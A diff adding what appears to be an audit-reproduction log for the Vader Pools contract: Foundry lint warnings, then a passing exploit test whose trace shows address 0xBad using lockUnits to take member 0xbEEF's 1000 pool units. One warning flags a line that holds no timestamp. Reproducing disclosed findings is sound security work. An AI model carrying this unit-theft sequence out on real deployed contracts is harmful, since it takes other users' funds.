@@ -1,0 +1,106 @@
+### ac_code4rena__2021-04-vader__H14 start 2026-12-03T13:46:15+00:00
+warning[missing-zero-check]: address parameter is used in a state write or value transfer without a zero-address check
+     ╭▸ contracts/code4rena/2021-04-vader/H14_Pools.sol:3976:67
+     │
+3976 │     function init(address _vader, address _usdv, address _router, address _factory, address _pool) public {
+     │                                                                   ━━━━━━━━━━━━━━━━
+     │
+     ╰ help: https://getfoundry.sh/forge/linting/missing-zero-check
+
+warning[missing-zero-check]: address parameter is used in a state write or value transfer without a zero-address check
+     ╭▸ contracts/code4rena/2021-04-vader/H14_Pools.sol:3976:85
+     │
+3976 │     function init(address _vader, address _usdv, address _router, address _factory, address _pool) public {
+     │                                                                                     ━━━━━━━━━━━━━
+     │
+     ╰ help: https://getfoundry.sh/forge/linting/missing-zero-check
+
+warning[block-timestamp]: usage of `block.timestamp` in a comparison may be manipulated by validators
+     ╭▸ contracts/code4rena/2021-04-vader/H14_Pools.sol:4000:17
+     │
+4000 │         require((block.timestamp - lastGranted) >= minGrantTime, "not too fast");
+     │                 ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+     │
+     ╰ help: https://getfoundry.sh/forge/linting/block-timestamp
+
+warning[erc20-unchecked-transfer]: ERC20 `transfer` or `transferFrom` call does not check the return value
+     ╭▸ contracts/code4rena/2021-04-vader/H14_Pools.sol:4002:9
+     │
+4002 │         iERC20(USDV).transfer(recipient, amount); 
+     │         ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+     │
+     ╰ help: https://getfoundry.sh/forge/linting/erc20-unchecked-transfer
+
+warning[reentrancy-events]: event emitted after an external call; reentrancy can reorder or fabricate logs that off-chain consumers rely on
+     ╭▸ contracts/code4rena/2021-04-vader/H14_Pools.sol:4026:9
+     │
+4026 │         emit MemberDeposits(_synth, _member, _amount, _weight, totalWeight);
+     │         ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+     │
+     ╰ help: https://getfoundry.sh/forge/linting/reentrancy-events
+
+warning[reentrancy-events]: event emitted after an external call; reentrancy can reorder or fabricate logs that off-chain consumers rely on
+     ╭▸ contracts/code4rena/2021-04-vader/H14_Pools.sol:4050:9
+     │
+4050 │         emit MemberHarvests(synth, _member, reward, _weight, totalWeight);
+     │         ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+     │
+     ╰ help: https://getfoundry.sh/forge/linting/reentrancy-events
+
+warning[erc20-unchecked-transfer]: ERC20 `transfer` or `transferFrom` call does not check the return value
+     ╭▸ contracts/code4rena/2021-04-vader/H14_Pools.sol:4039:13
+     │
+4039 │             iERC20(USDV).transfer(POOLS, reward); 
+     │             ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+     │
+     ╰ help: https://getfoundry.sh/forge/linting/erc20-unchecked-transfer
+
+warning[erc20-unchecked-transfer]: ERC20 `transfer` or `transferFrom` call does not check the return value
+     ╭▸ contracts/code4rena/2021-04-vader/H14_Pools.sol:4043:13
+     │
+4043 │             iERC20(VADER).transfer(POOLS, reward); 
+     │             ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+     │
+     ╰ help: https://getfoundry.sh/forge/linting/erc20-unchecked-transfer
+
+warning[block-timestamp]: usage of `block.timestamp` in a comparison may be manipulated by validators
+     ╭▸ contracts/code4rena/2021-04-vader/H14_Pools.sol:4064:12
+     │
+4064 │         if(reward >= _reserve) {
+     │            ━━━━━━━━━━━━━━━━━━
+     │
+     ╰ help: https://getfoundry.sh/forge/linting/block-timestamp
+
+warning[block-timestamp]: usage of `block.timestamp` in a comparison may be manipulated by validators
+     ╭▸ contracts/code4rena/2021-04-vader/H14_Pools.sol:4088:17
+     │
+4088 │ …     require((block.timestamp - mapMemberSynth_lastTime[_member][_synth]) >= minimumDepositTime, "DepositTime");    // stops attacks
+     │               ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+     │
+     ╰ help: https://getfoundry.sh/forge/linting/block-timestamp
+
+### build_exit=0
+No files changed, compilation skipped
+
+Ran 1 test for poc/ac_code4rena__2021-04-vader__H14/Pools_poc.t.sol:Pools_poc
+[PASS] test_lockUnits_stealsMemberUnits() (gas: 99629)
+Traces:
+  [104429] Pools_poc::test_lockUnits_stealsMemberUnits()
+    ├─ [2832] Pools::getMemberUnits(MockToken: [0x5991A2dF15A8F6A256D3Ec51E99254Cd3fb576A9], 0x000000000000000000000000000000000000bEEF) [staticcall]
+    │   └─ ← [Return] 1000
+    ├─ [2832] Pools::getMemberUnits(MockToken: [0x5991A2dF15A8F6A256D3Ec51E99254Cd3fb576A9], 0x0000000000000000000000000000000000000Bad) [staticcall]
+    │   └─ ← [Return] 0
+    ├─ [0] VM::prank(0x0000000000000000000000000000000000000Bad)
+    │   └─ ← [Return]
+    ├─ [49826] Pools::lockUnits(1000, MockToken: [0x5991A2dF15A8F6A256D3Ec51E99254Cd3fb576A9], 0x000000000000000000000000000000000000bEEF)
+    │   └─ ← [Stop]
+    ├─ [2832] Pools::getMemberUnits(MockToken: [0x5991A2dF15A8F6A256D3Ec51E99254Cd3fb576A9], 0x000000000000000000000000000000000000bEEF) [staticcall]
+    │   └─ ← [Return] 0
+    ├─ [2832] Pools::getMemberUnits(MockToken: [0x5991A2dF15A8F6A256D3Ec51E99254Cd3fb576A9], 0x0000000000000000000000000000000000000Bad) [staticcall]
+    │   └─ ← [Return] 1000
+    └─ ← [Stop]
+
+Suite result: ok. 1 passed; 0 failed; 0 skipped; finished in 3.61ms (160.31µs CPU time)
+
+Ran 1 test suite in 6.78ms (3.61ms CPU time): 1 tests passed, 0 failed, 0 skipped (1 total tests)
+### test_exit=0
